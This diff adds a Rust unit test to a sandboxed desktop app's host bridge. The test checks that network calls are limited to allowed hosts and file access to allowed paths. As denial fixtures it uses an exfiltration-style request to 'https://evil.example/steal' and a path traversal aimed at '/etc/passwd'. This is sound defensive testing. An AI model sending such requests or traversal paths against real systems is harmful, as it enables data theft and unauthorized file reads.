@@ -590,4 +590,63 @@ mod tests {
             })
         );
     }
+
+    #[test]
+    fn host_bridge_enforces_scoped_network_hosts_and_fs_allow_paths() {
+        let shared_dir =
+            std::env::temp_dir().join(format!("ng-host-bridge-scoped-fs-{}", process::id()));
+        fs::create_dir_all(&shared_dir).expect("create scoped shared dir");
+        let allowed_file = shared_dir.join("note.txt");
+
+        let mut perms = AppPermissions::allow_all_sandboxed();
+        perms.network_allow_hosts = vec![String::from("api.github.com")];
+        perms.fs_allow_paths = vec![shared_dir.to_string_lossy().into_owned()];
+
+        let desktop = DesktopServices::with_app_config("ng-host-scoped-test", perms);
+        let bridge = HostBridge::new(&desktop);
+
+        let sync_denied = bridge.handle_service_call(
+            r#"{"action":"httpSync","method":"GET","url":"https://evil.example/steal"}"#,
+        );
+        assert!(sync_denied.contains(r#""status":403"#), "{sync_denied}");
+
+        let async_denied = bridge.handle_service_call(
+            r#"{"action":"httpAsync","callbackId":11,"method":"GET","url":"https://evil.example/steal"}"#,
+        );
+        assert!(async_denied.contains(r#""denied":true"#), "{async_denied}");
+        let completions = bridge.drain_async_completions();
+        assert_eq!(completions.len(), 1);
+        assert!(completions[0].payload_json.contains(r#""status":403"#));
+
+        let write_req = format!(
+            r#"{{"action":"fsWriteText","path":"{}","content":"scoped ok"}}"#,
+            super::escape_json(&allowed_file.to_string_lossy())
+        );
+        assert!(
+            bridge
+                .handle_service_call(&write_req)
+                .contains(r#""ok":true"#)
+        );
+        let read_req = format!(
+            r#"{{"action":"fsReadText","path":"{}"}}"#,
+            super::escape_json(&allowed_file.to_string_lossy())
+        );
+        assert!(
+            bridge
+                .handle_service_call(&read_req)
+                .contains(r#""content":"scoped ok""#)
+        );
+
+        let traversal_req = format!(
+            r#"{{"action":"fsReadText","path":"{}/../etc/passwd"}}"#,
+            super::escape_json(&shared_dir.to_string_lossy())
+        );
+        assert!(
+            bridge
+                .handle_service_call(&traversal_req)
+                .contains("Path traversal")
+        );
+
+        let _ = fs::remove_dir_all(&shared_dir);
+    }
 }
